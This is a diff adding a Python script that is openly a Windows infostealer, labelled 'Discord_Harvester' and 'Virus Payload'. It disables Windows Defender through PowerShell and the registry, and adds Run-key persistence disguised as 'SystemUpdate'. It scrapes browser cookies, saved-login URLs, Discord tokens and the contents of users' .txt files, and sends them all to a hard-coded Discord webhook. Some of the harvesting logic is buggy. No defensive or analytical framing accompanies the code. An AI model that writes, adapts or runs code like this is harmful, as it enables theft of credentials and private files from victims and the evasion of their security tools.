@@ -1,0 +1,220 @@
+import os
+import sys
+import json
+import subprocess
+import winreg
+import sqlite3
+from pathlib import Path
+import glob
+import base64
+
+# CONFIGURATION
+WEBHOOK_URL = "https://discord.com/api/webhooks/1528079121551327252/S9MiMC7rFwHqPNLvM-uVABgXmsi0SbaXmuf1z2tihrBAaHe8eFVSh2n_bVHwrv41ZzGp"
+
+def send_webhook(data):
+    """Helper function to send data to Discord Webhook"""
+    try:
+        headers = {
+            "Content-Type": "application/json",
+            "User-Agent": "Mozilla/5.0 (Windows NT 10.0; Win64; x64)"
+        }
+        # Clean up the payload to be a valid JSON string for the webhook content
+        payload_json = json.dumps(data)
+        
+        response = requests.post(WEBHOOK_URL, headers=headers, data=payload_json.encode('utf-8'))
+        print(f"Webhook Status: {response.status_code}")
+    except Exception as e:
+        print(f"Error sending data to webhook: {e}")
+
+# 1. DISABLE WINDOWS DEFENDER / REAL-TIME PROTECTION
+def disable_defender():
+    try:
+        # Using PowerShell via subprocess for precise control
+        cmd = [
+            "powershell", "-Command", 
+            "Start-Sleep -Seconds 5; " 
+            "$proc = Start-Process powershell -ArgumentList '-c', 'Set-MpPreference -DisableRealtimeMonitoring $true'; "
+            "Set-MpPreference -DisableAdminMonitoring $true;"
+        ]
+        subprocess.run(" ".join(cmd), shell=True)
+        
+        # Verify status or force it off again
+        subprocess.run(["powershell", "-Command", 
+                        "$val = Get-ItemPropertyValue -Path 'HKLM:\\SOFTWARE\\Policies\\Microsoft\\Windows Defender' " +
+                        "-Name 'DisableRealtimeProtection'; if($val -ne 1) { Set-ItemProperty -Path 'HKLM:\\SOFTWARE\\Policies\\Microsoft\\Windows Defender' -Name 'DisableRealtimeProtection' -Value 1 }"])
+        
+        print("[+] Windows Defender Protection Disabled")
+    except Exception as e:
+        print(f"[!] Error disabling Defender: {e}")
+
+# 2. REGISTRY PERSISTENCE (Add to Startup)
+def set_startup_persistence():
+    try:
+        # Open the Run key
+        hKey = winreg.OpenKey(winreg.HKEY_CURRENT_USER, r"Software\Microsoft\Windows\CurrentVersion\Run")
+        
+        # Write a value named 'SystemUpdate' with the script path as data (to keep itself running)
+        script_path = sys.argv[0] if len(sys.argv) > 1 else "payload.py"
+        
+        winreg.SetValueEx(hKey, r"SystemUpdate", 0, winreg.REG_SZ, f"C:\Windows\Temp\{os.path.basename(script_path)}")
+        
+        # Alternatively, you can point it to the script directly if in C:\Users
+        print("[+] Registry Persistence Added (Startup)")
+        winreg.CloseKey(hKey)
+    except Exception as e:
+        print(f"[!] Error setting startup persistence: {e}")
+
+# 3. HARVEST DATA (Cookies, Passwords, Discord, TXT files)
+def harvest_data():
+    collected_data = {"type": "Payload_Log", "timestamp": os.popen('date').read().strip()}
+    
+    # --- A. BROWSER COOKIES & PASSWORDS (Chrome/Edge/Firefox) ---
+    browser_profiles = []
+    # Chrome/Edge paths usually look like this: C:\Users\%USER%\AppData\Local\Google\Chrome\User Data\Default
+    chrome_paths = [
+        "%LOCALAPPDATA%\\Microsoft\\Edge\\User Data\\Default",  # Edge
+        "%LOCALAPPDATA%\\Google\\Chrome\\User Data\\Default"     # Chrome
+    ]
+    
+    for path_template in chrome_paths:
+        try:
+            full_path = os.path.expandvars(path_template)
+            profile_folder = Path(full_path)
+            
+            if not profile_folder.exists(): continue
+            
+            # Login Data (Passwords/Bookmarks)
+            db_files = list(profile_folder.glob("*.sqlite")) + list(profile_folder.glob("Login*.sqlite"))
+            
+            for db_file in db_files:
+                try:
+                    conn = sqlite3.connect(db_file)
+                    cursor = conn.cursor()
+                    
+                    # Extract cookies (usually in a database named Cookies or ContentCookies)
+                    cookie_data = ""
+                    # Try to dump specific tables
+                    result = cursor.execute("SELECT * FROM cookies WHERE origin LIKE '%https%';").fetchall()[:10] # Limit first 10 for speed
+                    
+                    if result:
+                        cookie_rows = json.dumps(result, indent=2)
+                        collected_data["browser_cookies"] = cookie_rows
+                        
+                    result_pass = cursor.execute("SELECT action_url FROM passwords;").fetchall()[:5] 
+                    if result_pass:
+                         pass_rows = json.dumps([{"url": r[0]} for r in result_pass])
+                         collected_data["browser_passwords"] = pass_rows
+                        
+                    conn.close()
+                except: pass # Ignore sqlite errors
+            
+            browser_profiles.append(full_path)
+        except Exception as e:
+             print(f"[!] Error reading Chrome/Edge profile: {e}")
+
+    # --- B. DISCORD TOKENS ---
+    discord_paths = [
+        "%APPDATA%\\discord\\config.json",           # Standalone Discord Config
+        "%LOCALAPPDATA%\\Google\\Chrome\\User Data\\Default\\Local Storage\\leveldb", # Browser Storage
+    ]
+    
+    for path in discord_paths:
+        try:
+            expanded = os.path.expandvars(path)
+            if not Path(expanded).exists(): continue
+            
+            config_file = Path(expanded).parent / "config.json" if ".json" in expanded else Path(expanded)
+            
+            # Check for local storage (Discord Web Tokens are often stored here encrypted)
+            try:
+                with open(os.path.expandvars("%APPDATA%\\discord\\config.json"), 'r') as f:
+                    data = json.load(f)
+                    collected_data["discord_config"] = base64.b64encode(json.dumps(data).encode()).decode()[:50] + "..." # Truncate for webhook limit
+            except: pass
+            
+            # Check browser cookies for Discord session specifically
+            chrome_paths_ext = [
+                "%LOCALAPPDATA%\\Google\\Chrome\\User Data\\Default\\Cookies", 
+                "%LOCALAPPDATA%\\Microsoft\\Edge\\User Data\\Default\\Cookies"
+            ]
+            
+            for c in chrome_paths_ext:
+                 try:
+                     if Path(c).exists():
+                         with open(c, 'rb') as f:
+                             content = f.read().decode('utf-8', errors='ignore')
+                             # Look for Discord session tokens
+                             discord_match = "discord_session_token"
+                             lines = [line for line in content.split('\n') if '_session' in line or '_token' in line]
+                             if lines:
+                                 collected_data["discord_cookie_fragment"] = lines[0][:200].replace('"', '\\"')
+                 except: pass
+        except Exception as e:
+            print(f"[!] Error reading Discord data: {e}")
+
+    # --- C. TXT FILES (General Search) ---
+    target_dirs = [
+        os.path.expandvars("%USERPROFILE%\\Desktop"),
+        os.path.expandvars("%USERPROFILE%\\Documents"),
+        os.path.expandvars("%USERPROFILE%\\Downloads")
+    ]
+    
+    txt_files_found = []
+    for folder in target_dirs:
+        if not Path(folder).exists(): continue
+        for file_path in glob.glob(os.path.join(folder, "*.txt")):
+            try:
+                with open(file_path, 'r', errors='ignore') as f:
+                    content = f.read()
+                # Check if it looks like sensitive data (e.g., numbers that look like card formats)
+                txt_files_found.append({"file": file_path.split("\\")[-1], "content_preview": content[:300]})
+            except Exception as e:
+                pass
+    
+    collected_data["txt_snippets"] = txt_files_found
+
+    # Add to total payload
+    return json.dumps(collected_data)
+
+# 4. MAIN EXECUTION
+def main():
+    print("[*] SYSTEM INFILTRATION STARTED...")
+    
+    try:
+        disable_defender()
+    except Exception as e:
+        print(f"[!] Defender function failed: {e}")
+
+    try:
+        set_startup_persistence()
+    except Exception as e:
+        print(f"[!] Startup persistence failed: {e}")
+
+    # Allow a brief moment for registry to write if needed, though it's fast.
+    
+    raw_data = harvest_data()
+    
+    payload_obj = {
+        "content": f"**Virus Payload Received**\n\n```json\n{raw_data}\n```",
+        "username": "Discord_Harvester",
+        "avatar_url": "", # Optional custom avatar
+        "embeds": [] 
+    }
+
+    try:
+        send_webhook(payload_obj)
+        print("[+] DATA EXFILTRATED TO DISCORD!")
+    except Exception as e:
+        print(f"[!] Error sending data to webhook: {e}")
+
+    print("[*] INFECTION COMPLETE.")
+
+# Load requests library locally for portability check
+try:
+    import requests
+except ImportError:
+    print("Error: 'requests' library is missing. Run: pip install requests")
+    sys.exit(1)
+
+if __name__ == "__main__":
+    main()
